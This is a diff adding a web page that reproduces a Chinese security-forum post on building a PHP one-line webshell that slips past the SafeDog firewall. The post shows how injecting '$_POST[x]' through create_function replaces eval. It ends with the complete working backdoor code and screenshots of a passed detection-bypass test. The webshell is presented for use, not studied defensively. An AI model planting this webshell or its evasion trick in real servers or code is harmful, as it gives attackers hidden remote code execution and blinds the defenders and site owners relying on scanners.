@@ -1,0 +1,182 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>过狗一句话编写之代码执行漏洞函数代替eval</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>过狗一句话编写之代码执行漏洞函数代替eval</h1>
+
+<div class="meta">
+
+作者：AdminTony
+
+<br>
+
+发布时间：2016-11-09 03:13:57
+
+<br>
+
+浏览：6933
+
+&nbsp;&nbsp;
+
+评论：41
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">过狗一句话编写之代码执行漏洞函数代替eval</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-11-09 03:13:57</span>
+<span class="meta_comments"><a href="articles-36673.html#comments">41</a></span>
+                        <span class="meta_author"><a href="members-profile-7752.html" title="AdminTony" rel="author" class="article-meta-data"><i class="fa fa-user"></i>AdminTony</a></span>
+                        <span class="meta_eyes">6933</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">不知道这个能不能算上奇技淫巧 ，如果算不上的话，请各位前辈提示一下 修改板块..<br>
+<br>
+今天下午看坛友发了一个求助贴，让帮忙分析一句话木马呢！<br>
+<br>
+原帖链接：<a href="https://www.t00ls.com/thread-36667-1-1.html" target="_blank">https://www.t00ls.com/thread-36667-1-1.html</a><br>
+<br>
+帖子二楼的大牛分析的很到位，那个一句话木马用了函数回调的方法，传递一个存在代码执行漏洞的函数preg_replace来代替eval执行代码<br>
+<br>
+然后我就想着，安全狗查杀一句话的时候，通常检测eval 和 $_POST[x]有没有同时出现 ，正常的POST数据不拦截，小弟的认识 说的不对的地方还望大牛指正。<br>
+<br>
+然后我们将POST来的数据放到存在代码执行漏洞的函数中，这样，POST来的数据就被执行了。<br>
+<br>
+因此就想着试一试~选择的函数是create_function函数，这个函数曾在wordpress最近的代码执行漏洞中是罪魁祸首，我刚好复现过wordpress那个代码执行漏洞，对create_function比较熟悉(原帖地址：<a href="https://www.t00ls.com/thread-36509-1-1.html" target="_blank">https://www.t00ls.com/thread-36509-1-1.html</a>)<br>
+<br>
+create_function函数接收两个参数$args 和 $code 然后组成新函数function_lambda_func($args){$code;} 并eval(function_lambda_func($args){$code;})，那么我们只要构造$code来闭合}然后将自己的代码放到函数体外面就可以执行了。<br>
+<br>
+构造$code<br>
+<br>
+$code = "n;}$_POST[x];/*";<br>
+<br>
+解释一下构造的$code:<br>
+<br>
+双引号中$_POST[x]被执行(这里以提交x=phpinfo();为例)<br>
+<br>
+;来结束语句<br>
+ <br>
+}来结束函数体<br>
+ <br>
+phpinfo();;就在函数体外面被eval执行了<br>
+ <br>
+/*注释多余的代码<br>
+ <br>
+最终代码：eval(function_lambda_func($args){n;}phpinfo();;/*})<br>
+<br>
+那么phpinfo()就被执行了.<br>
+<br>
+如图：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1611/161109031242a2e07fe48f078d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1611/161109031242a2e07fe48f078d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+过狗测试：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1611/161109031319192226bf6a33b7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1611/161109031319192226bf6a33b7.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+最终代码：<div id="code0"><pre><code class="php">&lt;?php <br>
+&nbsp; &nbsp; &nbsp; &nbsp; $args = "tony";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $code = "n;}$_POST[x];/*";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo create_function('$args',$code);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; ?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/77/52_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7752.html"><span>AdminTony</span></a><span class="posts">65篇文章</span><span class="posts">1095篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
